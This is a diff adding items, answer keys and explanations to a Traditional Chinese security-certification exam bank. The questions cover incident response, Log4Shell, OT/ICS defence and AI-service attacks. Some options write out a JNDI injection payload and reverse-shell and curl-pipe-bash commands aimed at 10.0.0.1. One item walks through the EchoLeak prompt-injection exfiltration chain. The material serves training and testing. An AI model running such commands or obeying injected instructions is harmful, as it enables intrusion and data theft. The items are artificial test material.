+          "text": "利用雲端工作負載保護平台（CWPP）掃描運行中的容器，識別並終止所有受感染的實例（Instance），同時觸發 CI/CD 流程以乾淨的映像檔重新部署"
+        },
+        {
+          "id": "opt_c",
+          "text": "立即重新部署整個 Kubernetes 叢集，並從原始的映像檔進行重新安裝"
+        },
+        {
+          "id": "opt_d",
+          "text": "手動登入每一台主機節點，一一找出並刪除惡意程序"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b"
+      ],
+      "explanation": "以 CWPP 識別並終止受感染實例、再以乾淨映像檔重新部署，能最快恢復服務；從已被污染的原始映像檔重裝無法清除威脅。",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "1"
+    },
+    {
+      "id": "q_intermediate_115-2_p_8",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "【題組 1】依題組情境，身為平台的資安應變經理，為了徹底解決此次事件暴露出的防護架構問題，並防止未來類似攻擊發生，平台應採取下列哪些防護強化措施？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "為所有開發人員的電腦安裝最新版的文書處理軟體"
+        },
+        {
+          "id": "opt_b",
+          "text": "在開發流程中導入容器映像檔掃描與簽章機制，確保僅有受信任的映像檔能被部署"
+        },
+        {
+          "id": "opt_c",
+          "text": "實施更嚴格的網路出口流量過濾規則（Egress Filtering），阻擋加密貨幣挖礦等異常的對外連線"
+        },
+        {
+          "id": "opt_d",
+          "text": "建立零信任網路原則，嚴格限制 Kubernetes 叢集內部不同服務之間的存取權限"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b",
+        "opt_c",
+        "opt_d"
+      ],
+      "explanation": "映像檔掃描簽章、出口流量過濾與叢集內零信任分段分別從來源、對外連線與橫向移動三面強化；文書軟體更新與本事件無關。",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "1"
+    },
+    {
+      "id": "q_intermediate_115-2_p_9",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "分析 WAF 攔截到的攻擊請求時，發現一段針對公司內部 Java Spring Boot 應用程式的封包，內容包含：${jndi:ldap://192.168.10.5/Exploit} 已知該伺服器的 JDK 版本較舊，未啟用 com.sun.jndi.ldap.object.trustURLCodebase=false。在無法立即升級應用程式碼的情況下，下列何項技術對直接阻斷此類遠端程式碼執行（Remote Code Execution, RCE）攻擊最為適切？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "在防火牆封鎖所有連往 192.168.10.5 的 TCP 80 流量"
+        },
+        {
+          "id": "opt_b",
+          "text": "將伺服器的 HTTPS 憑證更換為強加密演算法（如 RSA 4096）"
+        },
+        {
+          "id": "opt_c",
+          "text": "在 WAF 上啟用針對 jndi 關鍵字的輸入驗證規則"
+        },
+        {
+          "id": "opt_d",
+          "text": "停用 Web 伺服器的 HTTP TRACE 方法"
+        }
+      ],
+      "correctAnswers": [
+        "opt_c"
+      ],
+      "explanation": "此為 Log4Shell 的 JNDI 注入字串，無法立即升級時以 WAF 規則攔截 jndi 關鍵字屬虛擬修補，可直接阻斷利用嘗試。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_10",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "資安團隊收到一則關於「特定駭客組織利用零時差漏洞攻擊 VPN 設備」的威脅情資。在尚未釋出官方修補程式（Patch）前，下列何項緩解措施最具防護實效？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "實施虛擬修補（Virtual Patching），在 WAF 或 IPS 阻擋特定攻擊特徵"
+        },
+        {
+          "id": "opt_b",
+          "text": "忽略此情資，等待官方釋出正式修補程式後再處理"
+        },
+        {
+          "id": "opt_c",
+          "text": "要求全體員工重新申請 VPN 帳號"
+        },
+        {
+          "id": "opt_d",
+          "text": "立即公開招標並更換不同廠牌的 VPN 設備"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a"
+      ],
+      "explanation": "零時差尚無修補程式時，以 IPS/WAF 特徵阻擋的虛擬修補是最即時有效的緩解；等待或換設備都無法及時降低曝險。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_11",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "某政府機關在業務衝擊分析（Business Impact Analysis, BIA）後，針對某核心系統訂定目標：MTD（Maximum Tolerable Downtime）：8 小時；RTO（Recovery Time Objective）：12 小時；RPO（Recovery Point Objective）：4 小時。下列何者最能說明此規劃存在的問題？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "RTO 超過 MTD，可能導致系統完成復原時已超出業務可接受的中斷時間"
+        },
+        {
+          "id": "opt_b",
+          "text": "RTO 與 RPO 的設定差距較大，表示復原程序設計不完整"
+        },
+        {
+          "id": "opt_c",
+          "text": "RPO 與 MTD 間的差距可能造成備份頻率不足"
+        },
+        {
+          "id": "opt_d",
+          "text": "MTD 應與 RPO 保持相同數值，以利災難復原演練"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a"
+      ],
+      "explanation": "復原時間目標 RTO 必須小於最大可容忍中斷時間 MTD，否則系統尚未復原就已超出業務可承受範圍。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_12",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "某 CI 提供者規劃更新監控系統，採購文件已詳列功能規格、保固年限及教育訓練需求，但未要求廠商提供漏洞處理流程、安全更新機制、事件通報方式或產品生命週期支援資訊。驗收完成後，廠商表示相關內容將依未來維護需求另行討論。身為專案審查委員，下列何者最適合作為改善建議？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "將系統功能測試納入年度查核項目，並於維護期間逐步確認安全能力"
+        },
+        {
+          "id": "opt_b",
+          "text": "將設備更新責任納入維護契約內容，並要求維護廠商配合改善措施"
+        },
+        {
+          "id": "opt_c",
+          "text": "將產品生命週期納入採購與契約內容，作為驗收及後續維運依據"
+        },
+        {
+          "id": "opt_d",
+          "text": "將教育訓練及技術移轉納入驗收程序，並要求操作人員完成相關課程"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b"
+      ],
+      "explanation": "官方答案為 B（依 ACUPRO 依官方公告試題整理之答案表核對；原暫採 C 已更正）：採購文件未要求漏洞處理、安全更新與生命週期支援時，應將設備更新責任納入維護契約內容，並要求維護廠商配合改善措施，避免驗收後失去議約籌碼。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_13",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "某公司委託第三方廠商維護 ERP 系統，並提供專屬 VPN 帳號供遠端維護使用。近期 SOC 發現異常資料存取行為，經調查後確認攻擊者已入侵供應商環境，並利用遭竊之維護帳號成功登入公司內部系統。進一步分析發現，遭竊的常駐維護帳號可直接登入內部系統且不易察覺。為降低未來類似風險，下列何者最適合作為改善措施？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "導入動態權限存取機制"
+        },
+        {
+          "id": "opt_b",
+          "text": "增加弱點掃描頻率"
+        },
+        {
+          "id": "opt_c",
+          "text": "提高 MFA 驗證頻率"
+        },
+        {
+          "id": "opt_d",
+          "text": "要求供應商通過 ISO 20000 驗證"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a"
+      ],
+      "explanation": "常駐的供應商維護帳號被竊即可長期潛伏，導入即時、動態權限存取（用時申請、限時回收）能根本縮小此攻擊面。（答案經官方公告答案表核對一致）",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_14",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "某組織從合作單位接收到一份威脅情資通報，內容包含近期觀察到的攻擊行為特徵與相關指標，其中也帶入了 TLP（Traffic Light Protocol）。情資文件中明確標註為 TLP:AMBER，並說明該資訊僅供接收單位內部相關人員進行防護與應變參考，不適合對外公開散布。關於上述情資的使用方式，下列何者正確？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "將情資內容納入對外發布的資安報告中"
+        },
+        {
+          "id": "opt_b",
+          "text": "於組織內部資安相關人員間分享，用於防護與應變決策"
+        },
+        {
+          "id": "opt_c",
+          "text": "將情資轉交媒體單位以提高社會警覺"
+        },
+        {
+          "id": "opt_d",
+          "text": "將該情資完整轉發至公開社群平台，提醒其他組織注意"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b"
+      ],
+      "explanation": "TLP:AMBER 限接收單位內部相關人員（及有需要知道者）使用，不得對外公開、交媒體或轉發公開社群。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_15",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "企業網站遭受大規模分散式阻斷服務（DDoS）攻擊。經分析，攻擊流量特徵為大量的 HTTP GET 請求（Layer 7 Flood），導致後端資料庫耗盡連線數。下列哪些防護策略適用於此情境？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "啟用 CDN 服務，利用邊緣節點快取靜態內容以分流請求"
+        },
+        {
+          "id": "opt_b",
+          "text": "在防火牆上封鎖所有 UDP 流量"
+        },
+        {
+          "id": "opt_c",
+          "text": "設定 WAF 的速率限制（Rate Limiting），針對單一 IP 限制請求頻率"
+        },
+        {
+          "id": "opt_d",
+          "text": "實施人機驗證機制（如 CAPTCHA），過濾自動化機器人流量"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a",
+        "opt_c",
+        "opt_d"
+      ],
+      "explanation": "Layer 7 HTTP 洪水應以 CDN 分流、WAF 速率限制與人機驗證緩解；封鎖 UDP 與 HTTP 攻擊無關。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_16",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "在製造業場域中，OT 環境常存有無法更新修補程式的舊系統（Legacy OS）。在不影響生產線運作的前提下，下列哪些補償性控制措施（Compensating Controls）是適當的？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "依據普渡模型（Purdue Model）進行網路分段，設立工業 DMZ"
+        },
+        {
+          "id": "opt_b",
+          "text": "限制 OT 網路內的 USB 儲存裝置存取，並設置檢查站"
+        },
+        {
+          "id": "opt_c",
+          "text": "強制將所有 PLC 與 HMI 直接連網，以便遠端更新與維護"
+        },
+        {
+          "id": "opt_d",
+          "text": "部署被動式 OT 網路探針，監控異常指令與通訊行為"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a",
+        "opt_b",
+        "opt_d"
+      ],
+      "explanation": "網路分段、USB 管制與被動式監控都是不影響生產的補償控制；讓 PLC/HMI 直接連網反而大幅擴大攻擊面。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_17",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 2】依題組情境，下列何項是最有效、最優先需執行的防護與應變措施，以阻止紅隊進一步外洩 AI 模型或資料庫？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "重新訓練模型，使其更新權重，避免紅隊用原始模型成功外洩內容"
+        },
+        {
+          "id": "opt_b",
+          "text": "啟用 Token 流量管制機制，預防遭惡意大量使用"
+        },
+        {
+          "id": "opt_c",
+          "text": "立即在 AI Gateway 啟用行為異常偵測（Behavior Anomaly Detection），封鎖正在進行可疑快速查詢或非正常模式的 API Token"
+        },
+        {
+          "id": "opt_d",
+          "text": "立即將所有 AI API 關閉，包含內部與外部，以阻止任何存取"
+        }
+      ],
+      "correctAnswers": [
+        "opt_c"
+      ],
+      "explanation": "外洩進行中時，最優先是在 AI Gateway 以行為異常偵測封鎖可疑 Token，精準止血；全面關閉 API 衝擊營運，重新訓練緩不濟急。（答案經官方公告答案表核對一致）",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "2"
+    },
+    {
+      "id": "q_intermediate_115-2_p_18",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 2】依題組情境（AI 服務疑似資料外洩警訊），你身為資安事件應變小組成員，原卷附圖二列有八項應變動作（編號 1～8）。下列選項組合何者正確？（註：附圖二動作清單未能取得，選項僅有編號組合）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "2、3、4"
+        },
+        {
+          "id": "opt_b",
+          "text": "6、7、8"
+        },
+        {
+          "id": "opt_c",
+          "text": "1、2、5"
+        },
+        {
+          "id": "opt_d",
+          "text": "4、6、8"
+        }
+      ],
+      "correctAnswers": [
+        "opt_d"
+      ],
+      "explanation": "官方答案為 D（4、6、8）（依 ACUPRO 依官方公告試題整理之答案表核對；原暫採 C 已更正）。原卷附圖二的八項應變動作清單未能取得，無法逐項轉錄，本題列為未配齊，待取得官方試題附圖後補上動作清單。",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "2"
+    },
+    {
+      "id": "q_intermediate_115-2_p_19",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 2】依題組情境警訊（單一 API 權杖在六分鐘內取走三萬七千筆以上的 Embedding、查詢識別碼連續遞增，流量走 HTTPS 且無異常封包，GPU 負載正常），最合理的安全判斷為下列何項？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "屬於正常使用行為，因為 HTTPS 流量正常"
+        },
+        {
+          "id": "opt_b",
+          "text": "是傳統 Web 攻擊（如 XSS），應優先進行資料庫弱點掃描"
+        },
+        {
+          "id": "opt_c",
+          "text": "疑似 AI 資料外洩，需立即啟動事件應變及調查"
+        },
+        {
+          "id": "opt_d",
+          "text": "代表模型本身有漏洞，應立即重新訓練 AI 模型以修補問題"
+        }
+      ],
+      "correctAnswers": [
+        "opt_c"
+      ],
+      "explanation": "大量 Embedding 被單一權杖快速取走、識別碼連續遞增，雖走 HTTPS 仍屬疑似 AI 資料外洩，應立即啟動事件應變與調查。",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "2"
+    },
+    {
+      "id": "q_intermediate_115-2_p_20",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "【題組 2】依題組情境，某天 SOC（Security Operations Center，資安監控中心）收到警訊：單一 API 權杖在六分鐘內取走三萬七千筆以上的 Embedding，且查詢識別碼連續遞增，請判斷最可能代表下列哪些攻擊行為？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "資源耗盡攻擊"
+        },
+        {
+          "id": "opt_b",
+          "text": "模型竊取"
+        },
+        {
+          "id": "opt_c",
+          "text": "提示詞注入"
+        },
+        {
+          "id": "opt_d",
+          "text": "模型汙染攻擊"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b",
+        "opt_c"
+      ],
+      "explanation": "警訊顯示單一權杖短時間取走大量 Embedding，屬模型竊取，並伴隨提示詞注入手法；GPU 負載正常排除資源耗盡，訓練階段的模型汙染亦不符。",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "2"
+    },
+    {
+      "id": "q_intermediate_115-2_p_21",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "企業內部的某一台 AD Domain Controller（網域控制站）伺服器忽然出現異常高 CPU 使用率，且資安工程師同時觀察到 LSASS（本機安全認證子系統服務）流程被非預期程式存取。若以事件應變的角度來評估，下列何項最有可能是伺服器目前正面臨的威脅？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "攻擊者正在進行 Credential Stuffing，但是為了避免鎖定帳號，只嘗試了兩次就停止了"
+        },
+        {
+          "id": "opt_b",
+          "text": "攻擊者想要變更當前使用者的群組"
+        },
+        {
+          "id": "opt_c",
+          "text": "攻擊者正在利用 Zerologon 漏洞，想取得 AD 伺服器控制權"
+        },
+        {
+          "id": "opt_d",
+          "text": "攻擊者正在進行 Credential Dumping，想撈取 AD 伺服器機敏資料"
+        }
+      ],
+      "correctAnswers": [
+        "opt_d"
+      ],
+      "explanation": "非預期程式存取 LSASS 是憑證傾印（Credential Dumping，如 Mimikatz）的典型跡象，目的在竊取記憶體中的帳號憑據。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_22",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "近期發生多起攻擊者利用 AitM（Adversary-in-the-Middle）技術繞過多因子驗證的案例。若貴公司計畫升級現有的 MFA 機制以防禦此類攻擊，下列何項方案最為有效且符合 FIDO2 標準？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "部署實體安全設備（Security Key）驗證"
+        },
+        {
+          "id": "opt_b",
+          "text": "採用推播通知（Push Notification）並要求使用者點擊確認"
+        },
+        {
+          "id": "opt_c",
+          "text": "強制員工使用簡訊（SMS OTP）作為登入的第二因子"
+        },
+        {
+          "id": "opt_d",
+          "text": "實施複雜密碼策略，要求每 45 天更換一次並不得重複"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a"
+      ],
+      "explanation": "FIDO2 安全金鑰以來源綁定的公鑰簽章驗證，釣魚網站無法轉發重用，能有效防禦 AiTM；推播與簡訊 OTP 仍可被即時中繼。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_23",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "某企業導入 AI Agent 協助員工查詢內部文件及執行工作流程。某日發現 AI Agent 遭受 Prompt Injection 攻擊，導致機敏資訊被存取。資安團隊準備進行事件調查，以釐清攻擊過程及資料外洩範圍。若要提出相關告訴，應優先保存下列哪一項紀錄？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "AI 模型推論延遲與 GPU 使用率監控紀錄"
+        },
+        {
+          "id": "opt_b",
+          "text": "同一使用者短時間內多次觸發 Prompt Injection 防護規則之紀錄"
+        },
+        {
+          "id": "opt_c",
+          "text": "輸入內容安全檢查（Input Guardrail）所產生的策略違規事件紀錄"
+        },
+        {
+          "id": "opt_d",
+          "text": "使用者與 AI Agent 的互動紀錄及工具呼叫紀錄"
+        }
+      ],
+      "correctAnswers": [
+        "opt_d"
+      ],
+      "explanation": "互動與工具呼叫紀錄能完整還原注入內容、Agent 實際存取的資料與外洩範圍，是調查與提告的關鍵證據。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_24",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "在網路安全欺騙（Deception）偵測技術中有多種誘餌（Decoys）類型和互動程度，關於這些偵測技術，下列哪些描述最為正確？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "實體/完整作業系統誘餌（Real/Full OS decoys）的成本較低，易於大規模擴展部署"
+        },
+        {
+          "id": "opt_b",
+          "text": "低互動誘餌（Low-interaction decoys）模擬少量的網路協定和服務，以欺騙攻擊者"
+        },
+        {
+          "id": "opt_c",
+          "text": "中互動誘餌（Medium-interaction decoys）能讓攻擊者登入，並模擬真實服務回應"
+        },
+        {
+          "id": "opt_d",
+          "text": "高互動誘餌（High-interaction decoys）涉及使用真實的作業系統、服務和應用程式，可在安全的沙箱環境中觀察攻擊者行為"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b",
+        "opt_c",
+        "opt_d"
+      ],
+      "explanation": "互動程度越高越真實但成本越高：低互動僅模擬少量服務，中互動可登入並回應，高互動使用真實系統觀察行為；完整 OS 誘餌成本高、不易大規模部署。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_25",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 3】檢查工作站封包流量發現：該工作站大量以 TCP 445 與 135 埠掃描同網段主機，並伴隨大量 NTLMSSP_AUTH 驗證失敗；環境中未部署 Active Directory。根據此現象，攻擊者最可能正在利用下列何種技術進行滲透？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "使用 SNMP 暴力破解獲取網路拓樸資訊"
+        },
+        {
+          "id": "opt_b",
+          "text": "利用 SMB 漏洞（如 Eternal Blue 或是 SMB Ghost）搭配 Mimikatz 進行側向移動"
+        },
+        {
+          "id": "opt_c",
+          "text": "進行 ARP 欺騙以實施中間人攻擊（MITM）"
+        },
+        {
+          "id": "opt_d",
+          "text": "透過 Modbus/TCP 進行暫存器溢位攻擊（Buffer Overflow）"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b"
+      ],
+      "explanation": "現象為大量 TCP 445 與 135 掃描同網段並伴隨大量 NTLMSSP_AUTH 失敗，符合 SMB 漏洞利用加 Mimikatz 憑證傾印的側向移動；其餘選項的協定與埠號皆不符。（答案經官方公告答案表核對一致）",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "3"
+    },
+    {
+      "id": "q_intermediate_115-2_p_26",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 3】依題組情境，工控環境下的連線行為判定在隔離網段中，所截獲是一段非典型的流量：工作站向 PLC 發送 Function Code 90（0x5A）的指令，換言之是 FC 90。已知該環境主要使用 Schneider Electric 的 Modbus 設備，在正常維運僅會有涉及讀寫的（FC 3, 4, 6, 16）。關於此 FC 90 指令的描述，下列何者正確？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "這是標準的連線偵測（Keep-alive）封包，由防火牆自動產生"
+        },
+        {
+          "id": "opt_b",
+          "text": "非公開私有「Unity 協定」指令，可能用於遠端停機、下載韌體或更改程式邏輯"
+        },
+        {
+          "id": "opt_c",
+          "text": "這是正常的時鐘同步指令，不具威脅性"
+        },
+        {
+          "id": "opt_d",
+          "text": "這是 Modbus 的廣播指令，用於掃描網段內所有設備"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b"
+      ],
+      "explanation": "FC 90 是 Schneider Electric Unity 私有協定功能碼，可執行停機、韌體下載與程式邏輯變更，出現在隔離網段屬高度可疑。",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "3"
+    },
+    {
+      "id": "q_intermediate_115-2_p_27",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 3】依題組情境，鑑識與應變調查發現，攻擊者已成功控制一台與機械手臂連接 HMI（Human-Machine Interface）。該 HMI 運行的是嵌入式 Windows 7 系統。在不影響生產線即時通訊的前提下，若要進行記憶體採證（Memory Forensics），下列何種做法最能平衡「技術完整性」與「工控可用性」？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "使用 Velocity 的遠端外掛，直接在不掛載任何代理程式的情況下掃描物理記憶體"
+        },
+        {
+          "id": "opt_b",
+          "text": "立即拔除該 HMI 的電源，將硬碟取下進行鏡像（Mirroring）採證"
+        },
+        {
+          "id": "opt_c",
+          "text": "直接對該 HMI 執行 Kernel Panic 觸發藍屏，以獲取完整的 Memory Dump"
+        },
+        {
+          "id": "opt_d",
+          "text": "透過離線專用的取證 USB 工具，使用 Magnet RAM Capture 等輕量化工具提取，並密切監控 CPU 使用率"
+        }
+      ],
+      "correctAnswers": [
+        "opt_d"
+      ],
+      "explanation": "工控採證須不停機：以輕量化工具在運作中提取記憶體並監控 CPU，兼顧證據完整性與產線可用性；拔電或藍屏都會中斷生產。",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "3"
+    },
+    {
+      "id": "q_intermediate_115-2_p_28",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "【題組 3】依題組情境，針對深度防禦與隔離技術，為了徹底解決 IT/OT 整合後的邊界安全問題，防止類似的「隱蔽通道（Covert Channel）」再次出現，維運團隊決定在 Level 3（製造運營層）與 Level 4（企業辦公層）之間網路強化防護。下列哪些技術方法屬於純技術維運範疇且能有效降低風險？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "部署數據閘道器（Data Diode / One-way Gateway），確保數據只能從 OT 端單向流向 IT 端"
+        },
+        {
+          "id": "opt_b",
+          "text": "在交換器上啟動「Port Isolation」與「Sticky MAC」，限制未授權設備接入"
+        },
+        {
+          "id": "opt_c",
+          "text": "修改公司資安手冊，增加「嚴禁使用私人 USB」之條文並要求員工簽署聲明"
+        },
+        {
+          "id": "opt_d",
+          "text": "實施深度封包檢測（DPI），解析工控協定（如 S7Comm, EtherNet/IP）的酬載（Payload），監控非白名單內的 Function Code"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a",
+        "opt_b",
+        "opt_d"
+      ],
+      "explanation": "數據二極體、連接埠隔離與工控 DPI 皆為技術性邊界防護；修改手冊屬管理措施，不屬純技術維運範疇。",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "3"
+    },
+    {
+      "id": "q_intermediate_115-2_p_29",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "著名的 EchoLeak kill chain 如下：攻擊者寄送精心製作的電子郵件，內藏隱藏指令；使用者請 AI 助理摘要該信件時，助理依隱藏指令行事，嘗試把機密資料編入連結／圖片 URL 參數外洩（inline link 嘗試被遮罩、直接外部圖片被內容安全政策封鎖，改用 reference-style 連結並經白名單網域成功外洩）。請問此 kill chain 運用了下列哪一項技術？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "MCP Tool Poisoning"
+        },
+        {
+          "id": "opt_b",
+          "text": "Indirect Prompt Injection"
+        },
+        {
+          "id": "opt_c",
+          "text": "Model Supply Chain Attack"
+        },
+        {
+          "id": "opt_d",
+          "text": "Data Exfiltration via LLM"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b"
+      ],
+      "explanation": "EchoLeak 是把惡意指令藏在電子郵件等外部內容中，AI 助理讀取後照辦並外洩資料，屬間接提示詞注入。（答案經官方公告答案表核對一致）",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_30",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "在分析 Linux 主機上的可疑命令紀錄時，分析人員發現多筆疑似反彈 shell 的指令。下列哪一項「不」是常見的 shell 反彈指令？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "nc 10.0.0.1 1234 -e /bin/sh"
+        },
+        {
+          "id": "opt_b",
+          "text": "mknod a p; telnet 10.0.0.1 8080 0<a"
+        },
+        {
+          "id": "opt_c",
+          "text": "curl -s http://10.0.0.1 | bash"
+        },
+        {
+          "id": "opt_d",
+          "text": "bash -i >& /dev/tcp/10.0.0.1/8080 0>&1"
+        }
+      ],
+      "correctAnswers": [
+        "opt_c"
+      ],
+      "explanation": "curl 下載腳本直接執行屬下載執行而非建立反向連線的反彈 shell；其餘三者皆把 shell 的輸入輸出導向攻擊者主機。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_31",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "於作業系統為 Android 之行動裝置上進行動態分析時，若要執行程式碼注入（Code Injection）和函式掛鉤（Function Hooking）等技術，通常需要取得下列何種權限？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "App Sandbox Privileges Only"
+        },
+        {
+          "id": "opt_b",
+          "text": "Root Access"
+        },
+        {
+          "id": "opt_c",
+          "text": "Standard User Privileges"
+        },
+        {
+          "id": "opt_d",
+          "text": "Cloud Administrator Privileges"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b"
+      ],
+      "explanation": "跨越 App 沙箱對其他程序注入與掛鉤需要 Root 權限，一般使用者與沙箱權限不足。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_32",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "針對關鍵基礎設施（OT 環境）進行資安健診與滲透測試時，必須考量工業控制系統的特殊性。為了避免測試過程造成產線中斷或設備損壞，下列哪些測試策略是必須嚴格遵守的？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "對可程式邏輯控制器（PLC）或數據採集與監控系統（SCADA）執行主動式、高併發的弱點掃描以確保完整性"
+        },
+        {
+          "id": "opt_b",
+          "text": "優先採用被動式流量監聽（Passive Monitoring）來識別資產與漏洞"
+        },
+        {
+          "id": "opt_c",
+          "text": "在非生產環境（Staging）或維修期間（Maintenance Window）進行主動測試"
+        },
+        {
+          "id": "opt_d",
+          "text": "針對老舊系統強行安裝最新的端點偵測與回應（EDR）代理程式以獲取詳細日誌"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b",
+        "opt_c"
+      ],
+      "explanation": "OT 測試以被動監聽優先，主動測試限於非生產環境或維修期間；高併發掃描與強裝 EDR 都可能造成產線中斷。",
+      "year": "115-2",
+      "category": "資訊安全防護實務"
+    },
+    {
+      "id": "q_intermediate_115-2_p_33",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 4】根據題組情境的程序樹與事件時間軸，下列哪一項最合理地描述此事件的初始執行鏈？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "使用者開啟 Word 文件後，WINWORD.EXE 觸發 PowerShell，PowerShell 再啟動 rundll32.exe 載入可疑 DLL，後續出現 regsvr32.exe 對外連線"
+        },
+        {
+          "id": "opt_b",
+          "text": "WinUpdateSvc 服務建立於 09:12:46，因此可推論它是最早觸發整個程序鏈的來源"
+        },
+        {
+          "id": "opt_c",
+          "text": "explorer.exe 啟動 WINWORD.EXE 屬於正常使用者操作，因此後續所有子程序都應視為 Office 正常外掛行為"
+        },
+        {
+          "id": "opt_d",
+          "text": "regsvr32.exe 對外連線後觸發 rundll32.exe，再由 rundll32.exe 開啟 PowerShell，最後啟動 Word 文件"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a"
+      ],
+      "explanation": "程序樹顯示 WINWORD→PowerShell→rundll32→regsvr32 的父子關係，屬惡意文件觸發腳本的典型執行鏈；服務建立時間較晚，非源頭。（答案經官方公告答案表核對一致）",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "4"
+    },
